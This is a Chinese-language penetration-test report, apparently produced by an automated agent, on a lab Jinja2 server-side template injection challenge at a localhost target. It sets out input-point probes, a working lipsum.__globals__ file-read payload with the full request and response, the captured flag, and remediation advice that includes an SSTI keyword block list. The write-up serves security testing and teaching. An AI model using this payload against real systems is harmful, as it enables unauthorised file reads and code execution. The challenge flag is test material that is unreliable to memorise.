@@ -1,0 +1,199 @@
+# Jinja2 SSTI 渗透测试执行报告
+
+## 1. 任务概述
+
+| 项目 | 内容 |
+|------|------|
+| 目标地址 | http://127.0.0.1:32839/ |
+| 漏洞类型 | Server-Side Template Injection (SSTI) - Jinja2 |
+| 任务目标 | 定位注入点，确认 SSTI 存在，构建 RCE 利用链读取 flag.txt |
+| 执行状态 | 已完成 |
+| 获取 Flag | `flag{e7f1e7e4-3abe-4643-9d9e-e64a767bca8b}` |
+| 严重等级 | High (远程代码执行 / 任意文件读取) |
+
+## 2. 目标环境识别
+
+通过 simple_crawler 对目标进行初步爬取，获取以下信息：
+
+- **Web 框架**: FastAPI (ASGI)
+- **服务器**: uvicorn
+- **模板引擎**: Jinja2
+- **页面结构**: 单一根路径 `/`，返回 HTML 目录列表页面 (1238 字节)
+- **应用文件结构**:
+  ```
+  ./
+  main.py
+  prestart.sh
+  flag.txt
+  Dockerfile
+  templates/
+      index.html
+  ```
+- **入口点提示**: 页面文本明确写有 "You can call this URL with a username querystring parameter, anything you put there will be shown on the page."
+
+## 3. 执行过程与子任务结果
+
+### 3.1 输入点发现 (子任务 1-1-1 / 1-1-2 / 1-1-3)
+
+**GET 查询参数探测:**
+
+对 6 个参数名发送 `{{7*7}}` 探针，判定规则为响应体是否出现求值结果 `49`：
+
+| 参数名 | 请求 | 响应体 | 判定 |
+|--------|------|--------|------|
+| name | GET /?name={{7*7}} | 目录列表页 (1238 字节) | FAIL |
+| input | GET /?input={{7*7}} | 目录列表页 (1238 字节) | FAIL |
+| text | GET /?text={{7*7}} | 目录列表页 (1238 字节) | FAIL |
+| template | GET /?template={{7*7}} | 目录列表页 (1238 字节) | FAIL |
+| query | GET /?query={{7*7}} | 目录列表页 (1238 字节) | FAIL |
+| **username** | GET /?username={{7*7}} | `Welcome 49!` | **PASS** |
+
+**POST 表单探测:**
+
+- POST / 请求返回 HTTP 405 Method Not Allowed
+- 响应头 `allow: GET` 确认端点仅接受 GET 方法
+- POST 载体全部排除
+
+**Cookie / Header / 路径参数探测:**
+
+| 载体 | 注入内容 | 响应 | 判定 |
+|------|----------|------|------|
+| Cookie | `session={{7*7}}; user={{7*7}}` | 目录列表页 (1238 字节) | FAIL |
+| Header X-Template | `{{7*7}}` | 目录列表页 (1238 字节) | FAIL |
+| Header X-Input | `{{7*7}}` | 目录列表页 (1238 字节) | FAIL |
+| 路径参数 | `/{{7*7}}` | HTTP 404 Not Found | FAIL |
+
+**结论**: `username` 查询参数 (GET) 是唯一的 SSTI 注入入口点。
+
+### 3.2 SSTI 渲染行为深度验证 (子任务 1-2)
+
+对已确认入口点执行正向验证、负向对照和错误泄露观察三组实验：
+
+**正向验证 (全部通过):**
+
+| Payload | 预期 | 实际响应 | 结果 |
+|---------|------|----------|------|
+| `{{7*7}}` | 包含 49 | `Welcome 49!` | PASS |
+| `{{"test"}}` | 包含 test | `Welcome test!` | PASS |
+| `{% for i in range(3) %}{{i}}{% endfor %}` | 包含 012 | `Welcome 012!` | PASS |
+
+**负向对照 (通过):**
+
+| Payload | 预期 | 实际响应 | 结果 |
+|---------|------|----------|------|
+| `test123abc` | 原样回显 | `Welcome test123abc!` | PASS (排除硬编码) |
+
+**错误泄露观察:**
+
+| Payload | 实际响应 | 分析 |
+|---------|----------|------|
+| `{{undefined_var}}` | `Welcome !` | Jinja2 默认 Undefined 行为，渲染为空字符串 |
+| `{% invalid %}` | HTTP 500, "Internal Server Error" | 服务端捕获异常，未泄露 traceback 或模块名 |
+
+**结论**: SSTI 渲染行为已通过多组实验充分验证，确认 `username` 参数值被传入 Jinja2 模板引擎进行求值与逻辑执行。
+
+### 3.3 RCE 利用链构建与 Flag 读取 (子任务 1-3)
+
+**成功使用的利用路径**: 方案 C (lipsum 路径)
+
+构造 Payload:
+```
+{{lipsum.__globals__.__builtins__.open('flag.txt').read()}}
+```
+
+完整请求:
+```
+GET /?username=%7B%7Blipsum.__globals__.__builtins__.open%28%27flag.txt%27%29.read%28%29%7D%7D HTTP/1.1
+Host: 127.0.0.1:32839
+```
+
+完整响应:
+```
+HTTP/1.1 200 OK
+date: Fri, 11 Dec 2026 03:24:53 GMT
+server: uvicorn
+content-type: text/html; charset=utf-8
+Content-Length: 51
+
+Welcome flag{e7f1e7e4-3abe-4643-9d9e-e64a767bca8b}!
+```
+
+**技术原理**: Jinja2 内置全局对象 `lipsum` 的 `__globals__` 属性可访问 Python 模块命名空间，其中 `__builtins__` 包含 `open` 函数，从而绕过模板沙箱直接读取服务器文件。目标未对关键字进行任何过滤或 WAF 拦截。
+
+### 3.4 Fallback 分支: 源码泄露与路径枚举 (子任务 1-4)
+
+使用 batch_do_http_request 对 11 条常见泄露路径进行并发探测：
+
+| 路径 | 状态码 | 判定 |
+|------|--------|------|
+| /robots.txt | 404 | 无泄露 |
+| /sitemap.xml | 404 | 无泄露 |
+| /.git/HEAD | 404 | 无泄露 |
+| /.env | 404 | 无泄露 |
+| /source | 404 | 无泄露 |
+| /debug | 404 | 无泄露 |
+| /main.py | 404 | 无泄露 |
+| /prestart.sh | 404 | 无泄露 |
+| /flag.txt | 404 | 无法直接访问 |
+| /Dockerfile | 404 | 无泄露 |
+| /templates/index.html | 404 | 无泄露 |
+
+`/?debug=1` 参数未触发调试模式，返回与正常请求相同的目录列表页面。
+
+**结论**: Fallback 分支未发现额外源码泄露或隐藏路径。flag.txt 读取必须通过 SSTI RCE 利用链实现。
+
+### 3.5 漏洞证据整理与 RISK 记录 (子任务 1-5)
+
+- cybersecurity-risk 工具已在子任务 1-3 阶段落库，记录类型: rce，严重等级: high
+- 证据文件路径:
+  - 请求: `/home/djx/yakit-projects/temp/http-request-2714575931.txt`
+  - 响应: `/home/djx/yakit-projects/temp/http-response-198491086.txt`
+
+## 4. 漏洞详情
+
+| 字段 | 值 |
+|------|-----|
+| 目标 | http://127.0.0.1:32839/ |
+| 标题 | Jinja2 SSTI Leading to Arbitrary File Read |
+| 类型 | rce |
+| 严重等级 | high |
+| 入口参数 | username (GET query) |
+| 利用 Payload | `{{lipsum.__globals__.__builtins__.open('flag.txt').read()}}` |
+| 框架 | FastAPI + Jinja2 Templates + uvicorn |
+| WAF/过滤 | 无 |
+| 影响 | 远程代码执行 / 任意文件读取 |
+
+## 5. 否定结论归档
+
+以下假设经实验证伪，作为排除项记录：
+
+- GET 参数 `name`、`input`、`text`、`template`、`query` 均不触发模板渲染
+- POST 请求返回 405 Method Not Allowed，端点仅接受 GET
+- Cookie、自定义 Header、路径参数载体均无 SSTI 行为
+- 11 条常见源码泄露路径全部返回 404
+- `?debug=1` 未触发调试模式
+- `__subclasses__` 链与 `subprocess` 方案未实际使用 (lipsum 路径直接可达，优先级更高)
+
+## 6. 修复建议
+
+1. 禁止将用户输入直接嵌入 Jinja2 模板字符串，使用 `Template(render_template_string)` 时应将用户数据作为模板上下文变量传入而非拼接进模板源文本
+2. 对 Jinja2 模板引擎启用沙箱模式 (`jinja2.sandbox.SandboxedEnvironment`)，限制 `__globals__`、`__builtins__`、`__class__` 等危险属性的访问
+3. 在应用层实施输入过滤，拦截包含 `{{`、`{%`、`__class__`、`__mro__`、`__subclasses__`、`lipsum`、`__globals__`、`__builtins__` 等 SSTI 特征字符的请求
+4. 生产环境关闭调试模式，统一异常处理避免 500 错误暴露内部逻辑
+
+## 7. 工具调用统计
+
+| 子任务 | 工具调用次数 | 成功 | 失败 |
+|--------|-------------|------|------|
+| 1-1-1 GET 查询参数 SSTI 探测 | 6 | 6 | 0 |
+| 1-1-2 POST 表单字段 SSTI 探测 | 1 | 1 | 0 |
+| 1-1-3 Cookie 与 Header 载体 SSTI 探测 | 3 | 3 | 0 |
+| 1-2 SSTI 渲染行为深度验证 | 5 | 5 | 0 |
+| 1-3 Jinja2 RCE 利用链构建与 flag.txt 读取 | 3 | 3 | 0 |
+| 1-4 Fallback 源码泄露与路径枚举 | 2 | 2 | 0 |
+| 1-5 漏洞证据整理与 RISK 记录输出 | 2 | 2 | 0 |
+| **总计** | **22** | **22** | **0** |
+
+## 8. 最终结论
+
+目标 `http://127.0.0.1:32839/` 存在未过滤的 Jinja2 服务端模板注入漏洞。攻击者通过 GET 参数 `username` 注入模板表达式，利用 `lipsum.__globals__.__builtins__.open` 链实现任意文件读取，已成功获取 `flag.txt` 内容。该漏洞无 WAF 拦截、无关键字过滤，利用门槛低，属于高危 RCE 类漏洞。任务目标全部达成。
